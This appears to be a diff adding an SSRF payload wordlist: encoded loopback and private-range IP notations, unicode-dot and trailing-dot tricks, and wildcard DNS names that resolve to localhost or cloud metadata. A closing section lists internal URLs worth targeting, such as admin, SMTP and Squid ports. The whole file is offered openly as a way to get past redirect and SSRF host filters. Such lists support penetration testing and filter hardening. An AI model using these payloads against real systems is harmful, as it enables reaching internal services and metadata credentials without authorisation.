@@ -1,0 +1,55 @@
+# Loopback / internal host notations — for open-redirect -> SSRF filter bypass,
+# and for "only internal/whitelisted hosts" redirect validators.
+# Mix encodings freely; https://www.silisoftware.com/tools/ipconverter.php helps.
+
+# --- IPv4 loopback variants ---
+127.0.0.1
+127.1
+127.0.1
+2130706433            # decimal
+0x7f000001            # hex
+0x7f.0x00.0x00.0x01
+017700000001          # octal
+0177.0000.0000.0001
+127.000000000000.1    # zero-padded
+0
+127.127.127.127
+127.0.0.0
+
+# --- IPv6 loopback ---
+[::1]
+[0:0:0:0:0:0:0:1]
+[::ffff:127.0.0.1]
+[0:0:0:0:0:ffff:127.0.0.1]
+[::]
+
+# --- casing / trailing dot / ideographic-dot ---
+localhost
+LOCALHOST
+localhost.
+127.0.0.1.
+127。0。0。1
+127%E3%80%820%E3%80%820%E3%80%821
+①②⑦.⓪.⓪.⓪
+
+# --- decimal for common internal ranges ---
+3232235521            # 192.168.0.1
+3232235777            # 192.168.1.1
+0xc0a80014            # 192.168.0.20
+
+# --- wildcard DNS that resolves to loopback / internal (bypass "subdomains of X only") ---
+127.0.0.1.sslip.io
+lvh.me
+localtest.me
+traefik.me
+127.0.0.1.nip.io
+customer1.app.localhost.my.company.127.0.0.1.nip.io
+spoofed.burpcollaborator.net
+bugbounty.dod.network         # 127.0.0.2
+1ynrnhl.xip.io                # 169.254.169.254 (cloud metadata)
+
+# --- ports worth aiming a redirect->SSRF at ---
+http://[::]:80/
+http://[::]:25/               # SMTP
+http://[::]:3128/             # Squid
+http://127.0.0.1:8080/admin
